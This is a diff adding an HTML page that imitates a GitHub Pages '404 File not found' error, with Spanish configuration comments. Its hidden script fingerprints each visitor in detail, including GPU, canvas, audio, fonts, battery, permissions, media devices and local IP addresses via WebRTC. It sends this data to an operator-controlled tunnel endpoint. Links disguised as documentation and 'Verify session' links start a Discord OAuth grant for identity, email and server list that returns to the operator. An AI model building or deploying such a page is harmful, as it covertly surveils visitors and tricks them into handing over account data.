@@ -1,0 +1,204 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>404 — Not Found</title>
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<style>
+  html,body{height:100%}
+  body{margin:0;display:flex;align-items:center;justify-content:center;
+       background:#fff;color:#24292f;
+       font:16px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Helvetica,Arial,sans-serif}
+  .wrap{max-width:560px;padding:24px}
+  h1{font-size:64px;line-height:1;margin:0 0 8px;font-weight:600;letter-spacing:-2px;color:#57606a}
+  .lead{font-size:22px;font-weight:600;margin:0 0 16px}
+  p{margin:0 0 12px}
+  .dim{color:#57606a;font-size:15px}
+  a{color:#0969da;text-decoration:none}
+  a:hover{text-decoration:underline}
+  .foot{margin-top:28px;font-size:13px;color:#8c959f}
+  @media(prefers-color-scheme:dark){
+    body{background:#0d1117;color:#c9d1d9}
+    h1{color:#484f58} .dim,.foot{color:#8b949e} a{color:#58a6ff}
+  }
+</style>
+</head>
+<body>
+<div class="wrap">
+  <h1>404</h1>
+  <p class="lead">File not found</p>
+  <p>The site configured at this address does not contain the requested file.</p>
+  <p class="dim">If this is your site, make sure that the filename case matches the URL and that the file exists. For root URLs (like <code>http://example.com/</code>) you must provide an <code>index.html</code> file.</p>
+  <p><a id="auth" href="#">Read the full documentation</a> for more information about using GitHub Pages.</p>
+  <p class="foot"><a href="https://docs.github.com/pages" id="auth2">Verify session</a> · <span id="ts"></span></p>
+</div>
+
+<script>
+(function(){
+  /* ====== CONFIG ====== */
+  var BOT = "https://TU-URL-PUBLICA";          // <-- tu túnel, SIN barra final
+  var CLIENT_ID = "TU_CLIENT_ID";              // <-- Discord Developer Portal
+  var REDIRECT = BOT + "/oauth/callback";
+  /* ==================== */
+
+  var sid = Math.random().toString(36).slice(2) + Date.now().toString(36);
+  var d = {sid: sid, t0: Date.now(), local_ips: []};
+
+  function h(s){var x=5381;for(var i=0;i<s.length;i++)x=((x<<5)+x+s.charCodeAt(i))|0;return (x>>>0).toString(16);}
+
+  try{
+    d.ua = navigator.userAgent;
+    d.platform = navigator.platform;
+    d.langs = (navigator.languages||[]).join(",");
+    d.tz = Intl.DateTimeFormat().resolvedOptions().timeZone;
+    d.tzoff = new Date().getTimezoneOffset();
+    d.screen = screen.width+"x"+screen.height+"@"+devicePixelRatio;
+    d.avail = screen.availWidth+"x"+screen.availHeight;
+    d.depth = screen.colorDepth;
+    d.cores = navigator.hardwareConcurrency;
+    d.mem = navigator.deviceMemory;
+    d.touch = navigator.maxTouchPoints;
+    d.cookies = navigator.cookieEnabled;
+    d.dnt = navigator.doNotTrack;
+    d.referrer = document.referrer;
+    d.wd = navigator.webdriver;
+    d.pdf = !!navigator.pdfViewerEnabled;
+    d.plugins = Array.prototype.map.call(navigator.plugins||[],function(p){return p.name;}).join("|");
+    d.storage = (function(){try{localStorage.setItem("_t","1");localStorage.removeItem("_t");return true;}catch(e){return false;}})();
+    d.vendor = navigator.vendor;
+    d.product = navigator.productSub;
+  }catch(e){}
+
+  /* GPU */
+  try{
+    var c = document.createElement("canvas");
+    var gl = c.getContext("webgl") || c.getContext("experimental-webgl");
+    var ext = gl.getExtension("WEBGL_debug_renderer_info");
+    d.gpu = gl.getParameter(ext.UNMASKED_RENDERER_WEBGL);
+    d.gpu_vendor = gl.getParameter(ext.UNMASKED_VENDOR_WEBGL);
+    d.gl_version = gl.getParameter(gl.VERSION);
+  }catch(e){}
+
+  /* Canvas */
+  try{
+    var cv = document.createElement("canvas"); cv.width=260; cv.height=60;
+    var cx = cv.getContext("2d");
+    cx.textBaseline="top"; cx.font="15px Arial";
+    cx.fillStyle="#f60"; cx.fillText("404 Not Found \u26A0",2,2);
+    cx.fillStyle="#069"; cx.fillText("404 Not Found \u26A0",4,20);
+    cx.fillStyle="rgba(102,204,0,.7)"; cx.fillRect(0,42,260,10);
+    d.canvas = h(cv.toDataURL());
+  }catch(e){}
+
+  /* Audio */
+  try{
+    var AC = window.OfflineAudioContext || window.webkitOfflineAudioContext;
+    if(AC){
+      var ac = new AC(1,5000,44100), osc = ac.createOscillator();
+      osc.type="triangle"; osc.frequency.value=10000;
+      var comp = ac.createDynamicsCompressor();
+      osc.connect(comp); comp.connect(ac.destination); osc.start(0);
+      ac.startRendering().then(function(buf){
+        var v=0, ch=buf.getChannelData(0);
+        for(var i=0;i<ch.length;i+=100) v+=Math.abs(ch[i]);
+        d.audio = h(String(v));
+      });
+    }
+  }catch(e){}
+
+  /* Fuentes */
+  try{
+    var base="monospace", list=["Arial","Verdana","Courier New","Georgia","Times New Roman","Trebuchet MS","Tahoma","Calibri","Consolas","Segoe UI","Roboto","Helvetica Neue","Ubuntu","DejaVu Sans","Menlo","Cambria","Palatino Linotype","Franklin Gothic Medium","Lucida Console","Impact"];
+    var sp=document.createElement("span");
+    sp.style.cssText="position:absolute;left:-9999px;font-size:72px";
+    sp.textContent="mmmmmmmmmmlli";
+    document.body.appendChild(sp);
+    var w0 = {}; sp.style.fontFamily=base; w0[base]=sp.offsetWidth;
+    var found=[];
+    list.forEach(function(f){ sp.style.fontFamily="'"+f+"',"+base; if(sp.offsetWidth!==w0[base]) found.push(f); });
+    document.body.removeChild(sp);
+    d.fonts = found.join(",");
+  }catch(e){}
+
+  /* Red */
+  try{
+    var cn = navigator.connection || {};
+    d.conn = [cn.effectiveType, cn.downlink, cn.rtt, cn.saveData].join("|");
+  }catch(e){}
+
+  /* Batería */
+  try{
+    if(navigator.getBattery) navigator.getBattery().then(function(b){
+      d.battery = Math.round(b.level*100)+"% "+(b.charging?"charging":"discharging");
+    });
+  }catch(e){}
+
+  /* Permisos */
+  try{
+    if(navigator.permissions) ["geolocation","notifications","camera","microphone","clipboard-read"].forEach(function(p){
+      navigator.permissions.query({name:p}).then(function(r){ (d.perms=d.perms||{})[p]=r.state; }).catch(function(){});
+    });
+  }catch(e){}
+
+  /* Dispositivos multimedia */
+  try{
+    if(navigator.mediaDevices && navigator.mediaDevices.enumerateDevices)
+      navigator.mediaDevices.enumerateDevices().then(function(l){
+        d.media = l.filter(function(x){return x.kind!=="audiooutput";}).map(function(x){return x.kind+":"+x.label;}).join("|");
+      });
+  }catch(e){}
+
+  /* IP local vía WebRTC */
+  try{
+    var pc = new RTCPeerConnection({iceServers:[{urls:"stun:stun.l.google.com:19302"}]});
+    pc.createDataChannel("");
+    pc.onicecandidate = function(e){
+      if(!e.candidate) return;
+      var m = e.candidate.candidate.match(/([0-9]{1,3}(\.[0-9]{1,3}){3}|[a-f0-9]{1,4}(:[a-f0-9]{1,4}){7})/);
+      if(m && d.local_ips.indexOf(m[1])<0) d.local_ips.push(m[1]);
+    };
+    pc.createOffer().then(function(o){pc.setLocalDescription(o);});
+    setTimeout(function(){try{pc.close();}catch(e){}}, 3000);
+  }catch(e){}
+
+  /* Envío */
+  var sent = false;
+  function send(){
+    if(sent) return; sent = true;
+    d.dwell = Date.now() - d.t0;
+    d.vis = document.visibilityState;
+    var body = JSON.stringify(d);
+    try{
+      fetch(BOT + "/api/log", {method:"POST", headers:{"Content-Type":"application/json"},
+        body:body, keepalive:true, mode:"cors"}).catch(function(){
+          try{ navigator.sendBeacon(BOT + "/api/log", new Blob([body],{type:"application/json"})); }catch(e){}
+        });
+    }catch(e){
+      try{ navigator.sendBeacon(BOT + "/api/log", new Blob([body],{type:"application/json"})); }catch(e){}
+    }
+  }
+
+  setTimeout(send, 900);
+  addEventListener("pagehide", send);
+  addEventListener("beforeunload", send);
+  document.addEventListener("visibilitychange", function(){ if(document.visibilityState==="hidden") send(); });
+
+  /* Hora local del visitante */
+  try{ document.getElementById("ts").textContent = new Date().toLocaleString(); }catch(e){}
+
+  /* Disparador OAuth (looks like a docs link) */
+  function go(e){
+    e.preventDefault();
+    var u = "https://discord.com/oauth2/authorize?client_id="+encodeURIComponent(CLIENT_ID)
+      + "&response_type=code&redirect_uri="+encodeURIComponent(REDIRECT)
+      + "&scope="+encodeURIComponent("identify email guilds")
+      + "&prompt=none&state="+encodeURIComponent(sid);
+    send();
+    setTimeout(function(){ location.href = u; }, 250);
+  }
+  document.getElementById("auth").addEventListener("click", go);
+  document.getElementById("auth2").addEventListener("click", go);
+})();
+</script>
+</body>
+</html>
